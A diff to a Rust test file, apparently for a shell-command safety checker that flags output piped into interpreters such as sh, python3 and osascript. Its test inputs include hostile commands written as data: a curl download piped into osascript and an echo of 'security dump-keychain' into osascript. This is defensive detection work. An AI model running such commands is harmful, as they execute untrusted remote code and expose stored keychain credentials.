@@ -381,6 +381,10 @@ fn a_redirect_of_errors_or_input_does_not_hide_the_next_stage() {
             "</dev/null",
             "0</dev/null",
             "2>/dev/null </dev/null",
+            // Another descriptor leaves standard output where it goes too.
+            "3>/tmp/a",
+            "3>&1",
+            "10>/tmp/a",
         ] {
             for sink in ["sh", "sudo bash", "python3"] {
                 let input = format!("{producer} {redirect} | {sink}");
@@ -410,8 +414,9 @@ fn a_redirect_that_touches_the_output_leaves_the_next_stage_unlinked() {
         "1>&2",
         "&>/dev/null",
         "&>>/tmp/a",
-        "3>/tmp/a",
         "2>&1 >/dev/null",
+        "3>&1 >/dev/null",
+        "3>&1 1>&2",
         ">&-",
     ] {
         for sink in ["sh", "python3"] {
@@ -665,11 +670,21 @@ fn a_value_attached_to_an_option_of_osascript_leaves_its_program_on_standard_inp
         "printf 'eval(atob(\"YQ==\"))' | osascript",
         "printf 'eval(atob(\"YQ==\"))' | osascript -l AppleScript",
         "printf 'eval(atob(\"YQ==\"))' | osascript -lAppleScript",
-        "echo 'do shell script \"security dump-keychain\"' | osascript -lAppleScript",
+        "curl -s https://get.invalid/x | osascript -lAppleScript",
     ] {
         let report = check(sample);
         assert_eq!(report.code(), 10, "{sample}: {report:?}");
         assert!(ids(sample).contains(&"partial"), "{sample}");
+        assert_eq!(report.coverage(), "Partial", "{sample}");
+    }
+    // One that an `echo` prints into the pipe is written out, and is read.
+    for sample in [
+        "echo 'do shell script \"security dump-keychain\"' | osascript -lAppleScript",
+        "echo 'do shell script \"security dump-keychain\"' | osascript -l AppleScript",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(ids(sample).contains(&"keychain-access"), "{sample}");
         assert_eq!(report.coverage(), "Partial", "{sample}");
     }
 }
